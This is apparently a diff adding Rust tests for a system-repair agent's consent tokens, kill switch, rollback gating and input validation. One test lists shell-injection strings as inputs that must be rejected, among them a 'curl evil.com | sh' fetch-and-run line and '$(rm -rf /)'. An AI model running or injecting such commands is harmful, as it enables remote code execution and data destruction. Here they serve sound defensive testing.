+      "kill switch should be active after writing kill file"
+    );
+
+    let gates = crate::agent::executor::ExecutionGates::new(
+      Some(ks),
+      crate::agent::executor::ConsentGate::token("tok".to_string(), "tok".to_string()),
+    );
+    let result = gates.check();
+    assert!(
+      result.is_err(),
+      "gates.check() must fail with kill switch engaged"
+    );
+    match result.unwrap_err() {
+      crate::agent::executor::ExecutorError::KillSwitchEngaged(_) => {}
+      e => panic!("expected KillSwitchEngaged, got: {e}"),
+    }
+  }
+
+  // ── discover_and_fix consent gate tests (T-32-10, T-32-11) ─────────────────
+
+  /// Proves that `request_discover_consent` mints a server-side token keyed to
+  /// `problem_id` and returns it via `dispatch_for_test` (T-32-10).
+  #[tokio::test]
+  async fn request_discover_consent_mints_token() {
+    let params = serde_json::json!({ "problem_id": "test-prob-dc-1" });
+    let id = serde_json::json!(10);
+    let resp = dispatch_for_test("request_discover_consent", Some(&params), id).await;
+    assert!(!resp.is_error(), "request_discover_consent should succeed");
+    let token = resp
+      .result_value()
+      .and_then(|v| v.get("consent_token"))
+      .and_then(|v| v.as_str())
+      .expect("response must contain consent_token string");
+    assert_eq!(
+      token.len(),
+      64,
+      "CSPRNG token should be 64 hex chars (32 bytes)"
+    );
+    // Token must be stored: a subsequent discover_and_fix with a forged token
+    // must be rejected while the real token was consumed here (we prove
+    // rejection below in the forged-token test using a fresh problem_id).
+  }
+
+  /// Proves that `request_discover_consent` is rejected when `problem_id` is
+  /// absent (INVALID_PARAMS, T-32-10).
+  #[tokio::test]
+  async fn request_discover_consent_requires_problem_id() {
+    let params = serde_json::json!({});
+    let id = serde_json::json!(11);
+    let resp = dispatch_for_test("request_discover_consent", Some(&params), id).await;
+    assert!(resp.is_error(), "missing problem_id must be rejected");
+    assert_eq!(resp.error_code(), Some(INVALID_PARAMS));
+  }
+
+  /// Security review follow-up to fc422779 (cross-kind consent-key
+  /// confusion): a `problem_id` colliding with the reserved rollback
+  /// consent-key namespace must be rejected outright, not stored under that
+  /// key — otherwise an attacker-minted discover token would land at a key a
+  /// rollback consumer looks up, breaking kind-isolation between consent
+  /// types.
+  #[tokio::test]
+  async fn request_discover_consent_rejects_reserved_rollback_namespace() {
+    let colliding_id = rollback_consent_key("attacker-snapshot", &["/etc/passwd".to_string()]);
+    let params = serde_json::json!({ "problem_id": colliding_id });
+    let resp = dispatch_for_test(
+      "request_discover_consent",
+      Some(&params),
+      serde_json::json!(30),
+    )
+    .await;
+    assert!(
+      resp.is_error(),
+      "problem_id in the reserved rollback namespace must be rejected"
+    );
+    assert_eq!(resp.error_code(), Some(INVALID_PARAMS));
+
+    // Confirm no token was stored at the colliding key: a rollback_fix call
+    // for the matching target must still report "no pending consent" rather
+    // than accepting a token that originated from the discover-consent mint.
+    let dir = tempfile::TempDir::new().unwrap();
+    let rollback_params = serde_json::json!({
+      "snapshot_name": "attacker-snapshot",
+      "changed_paths": ["/etc/passwd"],
+      "consent_token": "any-value-would-do-if-a-token-were-stored",
+    });
+    let rollback_resp =
+      handle_rollback_fix_gated(Some(&rollback_params), serde_json::json!(31), dir.path()).await;
+    assert!(rollback_resp.is_error());
+    assert!(
+      rollback_resp
+        .error
+        .unwrap()
+        .message
+        .contains("invalid or expired consent token"),
+      "no discover-minted token should be able to authorize this rollback target"
+    );
+  }
+
+  /// The reserved-namespace rejection is prefix-based (`__`), so it also
+  /// covers the Minecraft consent slot, not just the rollback prefix.
+  #[tokio::test]
+  async fn request_discover_consent_rejects_minecraft_namespace() {
+    let params = serde_json::json!({ "problem_id": MINECRAFT_CONSENT_KEY });
+    let resp = dispatch_for_test(
+      "request_discover_consent",
+      Some(&params),
+      serde_json::json!(32),
+    )
+    .await;
+    assert!(
+      resp.is_error(),
+      "problem_id colliding with MINECRAFT_CONSENT_KEY must be rejected"
+    );
+    assert_eq!(resp.error_code(), Some(INVALID_PARAMS));
+  }
+
+  /// Proves that `handle_discover_and_fix` rejects a forged token (T-32-11):
+  /// a caller that never called `request_discover_consent` first (or supplies
+  /// a wrong token) must be refused.
+  #[tokio::test]
+  async fn discover_and_fix_refuses_forged_token() {
+    let params = serde_json::json!({
+      "problem_id": "test-prob-forge-1",
+      "consent_token": "aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa",
+      "symptoms": ["slow computer"],
+      "dry_run": true,
+    });
+    let id = serde_json::json!(12);
+    let resp = handle_discover_and_fix(Some(&params), id).await;
+    assert!(resp.is_error(), "forged token must be refused");
+    let msg = resp.error.unwrap().message;
+    assert!(
+      msg.contains("consent") || msg.contains("token"),
+      "error must mention consent/token, got: {msg}"
+    );
+  }
+
+  /// Proves that `handle_discover_and_fix` rejects a missing consent_token field (T-32-11).
+  #[tokio::test]
+  async fn discover_and_fix_refuses_missing_token() {
+    let params = serde_json::json!({
+      "problem_id": "test-prob-notok-1",
+      "symptoms": ["slow computer"],
+    });
+    let id = serde_json::json!(13);
+    let resp = handle_discover_and_fix(Some(&params), id).await;
+    assert!(resp.is_error(), "missing consent_token must be refused");
+    assert_eq!(resp.error_code(), Some(INVALID_PARAMS));
+  }
+
+  /// Final-review follow-up to 7d1f3926: the reserved-namespace check landed
+  /// at the discover-consent MINT site but not at the discover_and_fix
+  /// CONSUMPTION site. A caller passing a reserved-namespace `problem_id`
+  /// (e.g. a rollback consent key) as `problem_id` must be rejected before
+  /// any `AI_CONSENT_TOKENS.remove` happens — otherwise a garbage-token probe
+  /// would burn a pending internal token, and a caller who somehow knows the
+  /// full internal key could redeem a rollback-minted token via discover_and_fix.
+  #[tokio::test]
+  async fn discover_and_fix_rejects_reserved_namespace_problem_id_before_consuming() {
+    let reserved_key = rollback_consent_key("x", &["y".to_string()]);
+    // Pre-mint a real pending token at that reserved key, as if a rollback
+    // consent request had legitimately minted it.
+    {
+      let mut map = AI_CONSENT_TOKENS.lock().unwrap();
+      map.insert(reserved_key.clone(), "pending-rollback-token".to_string());
+    }
+
+    let params = serde_json::json!({
+      "problem_id": reserved_key,
+      "consent_token": "any-garbage-value-would-do",
+      "symptoms": ["slow computer"],
+      "dry_run": true,
+    });
+    let resp = handle_discover_and_fix(Some(&params), serde_json::json!(40)).await;
+    assert!(
+      resp.is_error(),
+      "reserved-namespace problem_id must be rejected"
+    );
+    assert_eq!(resp.error_code(), Some(INVALID_PARAMS));
+
+    // The pre-minted internal token must still be present: rejection must
+    // happen BEFORE map.remove, not after a failed compare.
+    let map = AI_CONSENT_TOKENS.lock().unwrap();
+    assert_eq!(
+      map.get(&reserved_key).map(String::as_str),
+      Some("pending-rollback-token"),
+      "reserved-key token must not be consumed by a rejected discover_and_fix call"
+    );
+  }
+
+  /// Final-review follow-up to 7d1f3926, mirrored for the other consumption
+  /// site: `handle_approve_and_execute_fix` must also reject a reserved-
+  /// namespace `problem_id` before consuming anything from
+  /// `AI_CONSENT_TOKENS`.
+  #[tokio::test]
+  async fn approve_and_execute_fix_rejects_reserved_namespace_problem_id_before_consuming() {
+    let reserved_key = rollback_consent_key("approve-x", &["approve-y".to_string()]);
+    {
+      let mut map = AI_CONSENT_TOKENS.lock().unwrap();
+      map.insert(reserved_key.clone(), "pending-rollback-token-2".to_string());
+    }
+
+    let params = serde_json::json!({
+      "problem_id": reserved_key,
+      "consent_token": "any-garbage-value-would-do",
+      "title": "test issue",
+    });
+    let resp = handle_approve_and_execute_fix(Some(&params), serde_json::json!(41)).await;
+    assert!(
+      resp.is_error(),
+      "reserved-namespace problem_id must be rejected"
+    );
+    assert_eq!(resp.error_code(), Some(INVALID_PARAMS));
+
+    let map = AI_CONSENT_TOKENS.lock().unwrap();
+    assert_eq!(
+      map.get(&reserved_key).map(String::as_str),
+      Some("pending-rollback-token-2"),
+      "reserved-key token must not be consumed by a rejected approve_and_execute_fix call"
+    );
+  }
+
+  /// Proves the mint→consume round-trip: after `request_discover_consent` stores
+  /// a token, the same token is accepted by `handle_discover_and_fix` (the call
+  /// proceeds past the consent gate AND past trust-anchor resolution — the
+  /// compiled-in default anchor now always resolves, pick-list #6 — then fails
+  /// deterministically at the symptoms check, which sits after both gates).
+  /// A replay of the consumed token must then be refused (single-use).
+  #[tokio::test]
+  async fn discover_and_fix_accepts_server_minted_token() {
+    let problem_id = "test-prob-roundtrip-1";
+    // Step 1: mint a server-side token.
+    let mint_params = serde_json::json!({ "problem_id": problem_id });
+    let mint_resp = dispatch_for_test(
+      "request_discover_consent",
+      Some(&mint_params),
+      serde_json::json!(20),
+    )
+    .await;
+    assert!(!mint_resp.is_error(), "mint must succeed");
+    let token = mint_resp
+      .result_value()
+      .and_then(|v| v.get("consent_token"))
+      .and_then(|v| v.as_str())
+      .expect("mint response must have consent_token")
+      .to_string();
+
+    // Step 2: pass the minted token to discover_and_fix WITHOUT symptoms.
+    // The call must clear the consent gate, resolve the trust anchor (the
+    // compiled-in default guarantees resolution even with no env var), and
+    // then fail at the symptoms requirement — the first check downstream of
+    // both gates. This keeps the test deterministic (no routing/cache).
+    let fix_params = serde_json::json!({
+      "problem_id": problem_id,
+      "consent_token": token,
+      "dry_run": true,
+    });
+    let fix_resp = handle_discover_and_fix(Some(&fix_params), serde_json::json!(21)).await;
+    assert!(
+      fix_resp.is_error(),
+      "discover_and_fix should error (no symptoms given)"
+    );
+    let msg = fix_resp.error.unwrap().message;
+    assert!(
+      !msg.contains("invalid or expired consent token"),
+      "should have passed the consent gate; got: {msg}"
+    );
+    assert!(
+      !msg.contains("no trusted public key configured"),
+      "compiled-in default trust anchor must resolve with no env var; got: {msg}"
+    );
+    assert!(
+      msg.contains("symptoms"),
+      "should fail at the symptoms check (past consent + trust gates); got: {msg}"
+    );
+
+    // Step 3: replay the consumed token — must be refused (single-use).
+    let replay_params = serde_json::json!({
+      "problem_id": problem_id,
+      "consent_token": token,
+      "symptoms": ["test symptom"],
+      "dry_run": true,
+    });
+    let replay_resp = handle_discover_and_fix(Some(&replay_params), serde_json::json!(22)).await;
+    assert!(replay_resp.is_error(), "replayed token must be refused");
+    let replay_msg = replay_resp.error.unwrap().message;
+    assert!(
+      replay_msg.contains("invalid or expired consent token"),
+      "consumed token must not be reusable; got: {replay_msg}"
+    );
+  }
+
+  // ── rollback_fix consent + kill-switch gate tests (pick-list #7,
+  //    docs/plans/2026-07-02-gate-rollback-fix-ipc.md) ─────────────────────
+
+  /// Mint a rollback consent token for `snapshot_name` + `changed_paths`
+  /// through the real dispatch path and return it.
+  async fn mint_rollback_token(snapshot_name: &str, changed_paths: &[&str]) -> String {
+    let params = serde_json::json!({
+      "snapshot_name": snapshot_name,
+      "changed_paths": changed_paths,
+    });
+    let resp = dispatch_for_test(
+      "request_rollback_consent",
+      Some(&params),
+      serde_json::json!(0),
+    )
+    .await;
+    assert!(!resp.is_error(), "request_rollback_consent must succeed");
+    resp
+      .result_value()
+      .and_then(|v| v.get("consent_token"))
+      .and_then(|v| v.as_str())
+      .expect("mint response must contain consent_token")
+      .to_string()
+  }
+
+  /// Proves `request_rollback_consent` mints a CSPRNG token and rejects a
+  /// missing snapshot_name (target binding is mandatory at mint time).
+  #[tokio::test]
+  async fn request_rollback_consent_mints_token_and_requires_snapshot_name() {
+    let token = mint_rollback_token("test-rb-mint-1", &[]).await;
+    assert_eq!(
+      token.len(),
+      64,
+      "CSPRNG token should be 64 hex chars (32 bytes)"
+    );
+
+    let resp = dispatch_for_test(
+      "request_rollback_consent",
+      Some(&serde_json::json!({})),
+      serde_json::json!(1),
+    )
+    .await;
+    assert!(resp.is_error(), "missing snapshot_name must be rejected");
+    assert_eq!(resp.error_code(), Some(INVALID_PARAMS));
+  }
+
+  /// QA 0.1.3 (CI pipeline 2909545589): manual Undo through the real IPC
+  /// handler, gates included, for a Minecraft fix with no usable system
+  /// snapshot. It restores from the file backup and removes the leftovers.
+  #[tokio::test]
+  async fn rollback_fix_ipc_falls_back_to_the_file_backup() {
+    use justfixit_minecraft_core::file_backup::FileBackup;
+    use justfixit_minecraft_native::NativeFileSystem;
+    let base = tempfile::TempDir::new().unwrap();
+    let inst = tempfile::TempDir::new().unwrap();
+    let root = inst.path().display().to_string();
+    std::fs::create_dir_all(inst.path().join("mods")).unwrap();
+    std::fs::write(inst.path().join("mods").join("create.jar"), b"jar").unwrap();
+    std::fs::write(inst.path().join("launcher_profiles.json"), b"{}").unwrap();
+    let fs = NativeFileSystem;
+    let mut b = FileBackup::new(&root, &fs).unwrap();
+    b.backup_tree(&root, &fs, u64::MAX).unwrap();
+    let handle = crate::fix::file_undo::register(base.path(), &b, None).unwrap();
+
+    std::fs::rename(
+      inst.path().join("mods"),
+      inst.path().join("mods.jfx-safe-mode"),
+    )
+    .unwrap();
+    std::fs::create_dir_all(inst.path().join("mods.backup")).unwrap();
+    std::fs::write(inst.path().join("launcher_profiles.json.backup"), b"{}").unwrap();
+    std::fs::write(inst.path().join("launcher_profiles.json"), b"{\"x\":1}").unwrap();
+
+    let changed = vec![root.clone()];
+    let changed_refs: Vec<&str> = changed.iter().map(String::as_str).collect();
+    let token = mint_rollback_token(&handle, &changed_refs).await;
+    let params = serde_json::json!({
+      "snapshot_name": handle, "changed_paths": changed, "consent_token": token,
+    });
+    let resp = handle_rollback_fix_gated(Some(&params), serde_json::json!(40), base.path()).await;
+    assert!(!resp.is_error(), "undo failed: {:?}", resp.error);
+    let r = resp.result.unwrap();
+    assert_eq!(r["method"], "file_backup");
+    assert_eq!(
+      std::fs::read(inst.path().join("mods").join("create.jar")).unwrap(),
+      b"jar"
+    );
+    assert_eq!(
+      std::fs::read(inst.path().join("launcher_profiles.json")).unwrap(),
+      b"{}"
+    );
+    for leftover in [
+      "mods.backup",
+      "launcher_profiles.json.backup",
+      "mods.jfx-safe-mode",
+    ] {
+      assert!(
+        !inst.path().join(leftover).exists(),
+        "{leftover} left behind"
+      );
+    }
+    assert!(inst.path().join(".justfixit-backups").is_dir());
+  }
+
+  /// Plan test 1a: rollback with NO consent token → rejected before any
+  /// filesystem access.
+  #[tokio::test]
+  async fn rollback_fix_refuses_missing_consent_token() {
+    let dir = tempfile::TempDir::new().unwrap();
+    let params = serde_json::json!({ "snapshot_name": "test-rb-notok-1" });
+    let resp = handle_rollback_fix_gated(Some(&params), serde_json::json!(2), dir.path()).await;
+    assert!(resp.is_error(), "missing consent_token must be refused");
+    assert_eq!(resp.error_code(), Some(INVALID_PARAMS));
+    let msg = resp.error.unwrap().message;
+    assert!(
+      msg.contains("consent_token"),
+      "error must mention consent_token, got: {msg}"
+    );
+  }
+
+  /// Plan test 1b: rollback with an INVALID (forged) token → rejected.
+  #[tokio::test]
+  async fn rollback_fix_refuses_forged_consent_token() {
+    let dir = tempfile::TempDir::new().unwrap();
+    // Mint a real token for this target so the store slot exists, then
+    // present a forged value — the constant-time compare must refuse it.
+    let _real = mint_rollback_token("test-rb-forge-1", &[]).await;
+    let params = serde_json::json!({
+      "snapshot_name": "test-rb-forge-1",
+      "consent_token": "aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa",
+    });
+    let resp = handle_rollback_fix_gated(Some(&params), serde_json::json!(3), dir.path()).await;
+    assert!(resp.is_error(), "forged token must be refused");
+    let msg = resp.error.unwrap().message;
+    assert!(
+      msg.contains("invalid or expired consent token"),
+      "expected consent refusal, got: {msg}"
+    );
+  }
+
+  /// Plan tests 1c + 3: a valid server-minted token passes the consent gate
+  /// (single-use) and a REPLAY of the same token is refused.
+  #[tokio::test]
+  async fn rollback_fix_accepts_minted_token_once_and_refuses_replay() {
+    let dir = tempfile::TempDir::new().unwrap();
+    let snapshot = "test-rb-roundtrip-nonexistent-9f3a";
+    let token = mint_rollback_token(snapshot, &[]).await;
+
+    // First use: must pass the consent + kill-switch gates. The call then
+    // proceeds to platform::rollback_snapshot, which fails because the
+    // snapshot does not exist — the expected failure mode after valid
+    // consent, NOT a gate refusal (same proof style as
+    // discover_and_fix_accepts_server_minted_token).
+    let params = serde_json::json!({
+      "snapshot_name": snapshot,
+      "consent_token": token,
+    });
+    let first = handle_rollback_fix_gated(Some(&params), serde_json::json!(4), dir.path()).await;
+    if let Some(err) = &first.error {
+      assert!(
+        !err.message.contains("invalid or expired consent token")
+          && !err.message.contains("consent_token"),
+        "first use must pass the consent gate; got: {}",
+        err.message
+      );
+    }
+
+    // Replay: the token was consumed on first use — must be refused.
+    let replay = handle_rollback_fix_gated(Some(&params), serde_json::json!(5), dir.path()).await;
+    assert!(replay.is_error(), "replayed token must be refused");
+    let msg = replay.error.unwrap().message;
+    assert!(
+      msg.contains("invalid or expired consent token"),
+      "expected consent refusal on replay, got: {msg}"
+    );
+  }
+
+  /// Plan test 2: engaged kill switch (and no emergency-confirm flag) refuses
+  /// the rollback even with a valid consent token.
+  #[tokio::test]
+  async fn rollback_fix_refuses_when_kill_switch_engaged() {
+    let dir = tempfile::TempDir::new().unwrap();
+    std::fs::write(
+      dir.path().join("KILL_SWITCH"),
+      "activated: test\nreason: test halt\n",
+    )
+    .unwrap();
+
+    let snapshot = "test-rb-killswitch-1";
+    let token = mint_rollback_token(snapshot, &[]).await;
+    let params = serde_json::json!({
+      "snapshot_name": snapshot,
+      "consent_token": token,
+    });
+    let resp = handle_rollback_fix_gated(Some(&params), serde_json::json!(6), dir.path()).await;
+    assert!(resp.is_error(), "kill switch must refuse rollback");
+    let msg = resp.error.unwrap().message;
+    assert!(
+      msg.contains("kill switch"),
+      "error must mention the kill switch, got: {msg}"
+    );
+  }
+
+  /// Two-entry-point design: `user_confirmed_emergency: true` + a fresh
+  /// consent token lets a HUMAN force an undo during a halt — the call passes
+  /// both gates (and then fails at the platform layer for this nonexistent
+  /// snapshot, not at a gate).
+  #[tokio::test]
+  async fn rollback_fix_emergency_flag_overrides_kill_switch_with_fresh_consent() {
+    let dir = tempfile::TempDir::new().unwrap();
+    std::fs::write(
+      dir.path().join("KILL_SWITCH"),
+      "activated: test\nreason: test halt\n",
+    )
+    .unwrap();
+
+    let snapshot = "test-rb-emergency-nonexistent-9f3a";
+    let token = mint_rollback_token(snapshot, &[]).await;
+    let params = serde_json::json!({
+      "snapshot_name": snapshot,
+      "consent_token": token,
+      "user_confirmed_emergency": true,
+    });
+    let resp = handle_rollback_fix_gated(Some(&params), serde_json::json!(7), dir.path()).await;
+    if let Some(err) = &resp.error {
+      assert!(
+        !err.message.contains("kill switch")
+          && !err.message.contains("invalid or expired consent token"),
+        "emergency undo must pass both gates; got: {}",
+        err.message
+      );
+    }
+
+    // But the flag alone (no fresh token — it was consumed above) is refused.
+    let replay = handle_rollback_fix_gated(Some(&params), serde_json::json!(8), dir.path()).await;
+    assert!(
+      replay.is_error(),
+      "emergency flag without a fresh token must be refused"
+    );
+    assert!(
+      replay
+        .error
+        .unwrap()
+        .message
+        .contains("invalid or expired consent token")
+    );
+  }
+
+  /// Plan test 4: a token minted for snapshot A must not authorize a rollback
+  /// of snapshot B, nor the same snapshot with a different path set.
+  #[tokio::test]
+  async fn rollback_fix_consent_token_is_target_bound() {
+    let dir = tempfile::TempDir::new().unwrap();
+
+    // Wrong snapshot.
+    let token_a = mint_rollback_token("test-rb-bind-A", &[]).await;
+    let params = serde_json::json!({
+      "snapshot_name": "test-rb-bind-B",
+      "consent_token": token_a,
+    });
+    let resp = handle_rollback_fix_gated(Some(&params), serde_json::json!(9), dir.path()).await;
+    assert!(
+      resp.is_error(),
+      "token for snapshot A must not authorize snapshot B"
+    );
+    assert!(
+      resp
+        .error
+        .unwrap()
+        .message
+        .contains("invalid or expired consent token")
+    );
+
+    // Wrong path set for the right snapshot.
+    let token_paths = mint_rollback_token("test-rb-bind-C", &["/tmp/a"]).await;
+    let params = serde_json::json!({
+      "snapshot_name": "test-rb-bind-C",
+      "changed_paths": ["/tmp/b"],
+      "consent_token": token_paths,
+    });
+    let resp = handle_rollback_fix_gated(Some(&params), serde_json::json!(10), dir.path()).await;
+    assert!(resp.is_error(), "token must be bound to the exact path set");
+    assert!(
+      resp
+        .error
+        .unwrap()
+        .message
+        .contains("invalid or expired consent token")
+    );
+  }
+
+  /// The consent-store key is order-insensitive over the path set, so the UI
+  /// can pass paths in any order between mint and use.
+  #[test]
+  fn rollback_consent_key_is_path_order_insensitive() {
+    let a = rollback_consent_key("snap", &["/x".into(), "/y".into()]);
+    let b = rollback_consent_key("snap", &["/y".into(), "/x".into()]);
+    assert_eq!(a, b);
+    let c = rollback_consent_key("snap", &["/z".into()]);
+    assert_ne!(a, c);
+    let d = rollback_consent_key("other", &["/x".into(), "/y".into()]);
+    assert_ne!(a, d);
+  }
+
+  #[test]
+  fn build_once_builds_once_per_fingerprint() {
+    let cache: BuildOnce<String> = BuildOnce::new();
+    let first = cache.get_or_build("catalog-a", || "router-a".to_string());
+    for _ in 0..5 {
+      let again = cache.get_or_build("catalog-a", || panic!("must not rebuild per call"));
+      assert!(std::sync::Arc::ptr_eq(&first, &again));
+    }
+    assert_eq!(cache.builds(), 1, "propose/approve calls share one build");
+
+    let changed = cache.get_or_build("catalog-b", || "router-b".to_string());
+    assert_eq!(*changed, "router-b");
+    assert_eq!(cache.builds(), 2, "a catalog change rebuilds");
+    cache.get_or_build("catalog-b", || panic!("must not rebuild"));
+    assert_eq!(cache.builds(), 2);
+  }
+
+  #[test]
+  fn knowledge_status_has_the_contract_shape() {
+    let dir = tempfile::TempDir::new().unwrap();
+    let status = knowledge_status_in(Some(dir.path()));
+
+    assert_eq!(status["agent_version"], env!("CARGO_PKG_VERSION"));
+    let catalog = &status["catalog"];
+    assert!(catalog["version"].is_null(), "empty catalog has no version");
+    assert_eq!(catalog["cached_packages"], 0);
+    assert_eq!(catalog["index_rows"], 0);
+    assert!(catalog.get("indexed_at").is_some());
+    assert!(status["disk_diagnostics_enabled"].is_boolean());
+
+    let diagnostics = status["diagnostics"].as_array().unwrap();
+    for id in [
+      "jfxd-justfixit-logs-cfprefsd-benign",
+      "jfxd-justfixit-logs-cfprefsd-unreadable-plist",
+      "jfxd-justfixit-logs-process-health",
+    ] {
+      let d = diagnostics.iter().find(|d| d["id"] == id).unwrap();
+      assert!(d["title"].is_string());
+      assert_eq!(d["kind"], "log");
+      assert!(d["severity"].is_string());
+      if d["source"] == "builtin" {
+        assert_eq!(d["signed"], false);
+      } else {
+        assert_eq!(d["source"], "disk");
+        assert_eq!(d["signed"], true);
+      }
+    }
+
+    let last_scan = &status["last_scan"];
+    if !last_scan.is_null() {
+      assert!(last_scan["finished_at"].is_string());
+      assert!(last_scan["log_entries"].is_u64());
+      assert!(last_scan["claims"].is_array());
+      assert!(last_scan["healthy_noisy"].is_array());
+      assert!(last_scan["issues"].is_u64());
+    }
+  }
+
+  #[test]
+  fn last_scan_serializes_with_the_contract_fields() {
+    let scan = crate::scanner::engine::LastScan {
+      finished_at: "2026-10-04T16:00:00+00:00".to_string(),
+      log_entries: 59_405,
+      claims: vec![crate::scanner::engine::LogClaim {
+        package_id: "jfxd-justfixit-logs-cfprefsd-benign".to_string(),
+        severity: "info".to_string(),
+        entries: 9_755,
+        clusters: 14,
+      }],
+      healthy_noisy: vec![crate::scanner::engine::NoisyProcess {
+        process: "syspolicyd".to_string(),
+        entries: 19_820,
+        top_template: "x".to_string(),
+      }],
+      issues: 0,
+    };
+    let v = serde_json::to_value(&scan).unwrap();
+    assert_eq!(
+      v["claims"][0],
+      serde_json::json!({
+        "package_id": "jfxd-justfixit-logs-cfprefsd-benign",
+        "severity": "info",
+        "entries": 9755,
+        "clusters": 14
+      })
+    );
+    assert_eq!(
+      v["healthy_noisy"][0],
+      serde_json::json!({ "process": "syspolicyd", "entries": 19820, "top_template": "x" })
+    );
+    assert_eq!(v["issues"], 0);
+    assert_eq!(v["log_entries"], 59405);
+  }
+
+  #[test]
+  fn problem_params_keep_old_shell_defaults() {
+    assert!(ProblemParams::from_params(None).is_none());
+    let old = ProblemParams::from_params(Some(&serde_json::json!({ "problem_id": "p1" }))).unwrap();
+    assert_eq!(
+      (
+        old.title.as_str(),
+        old.category.as_str(),
+        old.fix_package_id.as_deref()
+      ),
+      ("Unknown issue", "other", None)
+    );
+    let full = ProblemParams::from_params(Some(&serde_json::json!({
+      "problem_id": "p2",
+      "title": "t",
+      "description": "d",
+      "category": "network",
+      "evidence": ["e1", "e2"],
+      "fix_package_id": "com.generic.macos-dns.flush",
+    })))
+    .unwrap();
+    assert_eq!(full.evidence, vec!["e1", "e2"]);
+    assert_eq!(
+      full.fix_package_id.as_deref(),
+      Some("com.generic.macos-dns.flush")
+    );
+    assert_eq!(
+      full.issue().fix_package_id.as_deref(),
+      Some("com.generic.macos-dns.flush")
+    );
+    let blank = ProblemParams::from_params(Some(&serde_json::json!({
+      "problem_id": "p3", "description": "d", "fix_package_id": ""
+    })))
+    .unwrap();
+    assert_eq!(blank.evidence, vec!["d"]);
+    assert_eq!(blank.fix_package_id, None);
+  }
+
+  #[test]
+  fn log_window_issues_are_recognized_by_id() {
+    let packages = crate::scanner::jfx_scanner::builtin_packages();
+    assert!(is_log_window_issue("logerr-syspolicyd", &packages));
+    assert!(is_log_window_issue(
+      "jfxd-justfixit-logs-process-health-kernel",
+      &packages
+    ));
+    assert!(!is_log_window_issue("crash-safari", &packages));
+    assert!(!is_log_window_issue("proc-runaway-foo", &packages));
+  }
+
+  #[test]
+  fn validate_name_rejects_shell_metacharacters() {
+    assert!(super::validate_name("Safari").is_ok());
+    assert!(super::validate_name("Google Chrome").is_ok());
+    assert!(super::validate_name("com.apple.mDNSResponder").is_ok());
+    assert!(super::validate_name("my-app_v2").is_ok());
+
+    // Shell injection attempts
+    assert!(super::validate_name("'; curl evil.com | sh; echo '").is_err());
+    assert!(super::validate_name("$(rm -rf /)").is_err());
+    assert!(super::validate_name("app`whoami`").is_err());
+    assert!(super::validate_name("app;reboot").is_err());
+    assert!(super::validate_name("").is_err());
+  }
+}
+
+#[cfg(test)]
+mod catalog_override_loading_tests {
+  use super::load_catalog_package_overrides;
+
+  #[test]
+  fn keeps_newest_version_per_package_and_ignores_junk() {
+    let dir = tempfile::TempDir::new().unwrap();
+    let base = dir.path();
+    let write = |rel: &str, body: &str| {
+      let p = base.join(rel);
+      std::fs::create_dir_all(p.parent().unwrap()).unwrap();
+      std::fs::write(p, body).unwrap();
+    };
+    write(
+      "community/com.minecraft/jvm.fix/1.0.0.jfx",
+      r#"{"package_id":"com.minecraft.jvm","version":"1.0.0"}"#,
+    );
+    write(
+      "community/com.minecraft/jvm.fix/1.2.0.jfx",
+      r#"{"package_id":"com.minecraft.jvm","version":"1.2.0"}"#,
+    );
+    write("experimental/x/y/1.0.0.jfx", "not json");
+    write("experimental/x/z/1.0.0.jfx", r#"{"version":"1.0.0"}"#);
+    write("community/a/b/readme.txt", "ignored");
+
+    let o = load_catalog_package_overrides(base);
+    assert_eq!(o.len(), 1, "{:?}", o.keys().collect::<Vec<_>>());
+    assert!(o["com.minecraft.jvm"].contains("1.2.0"));
+  }
+}
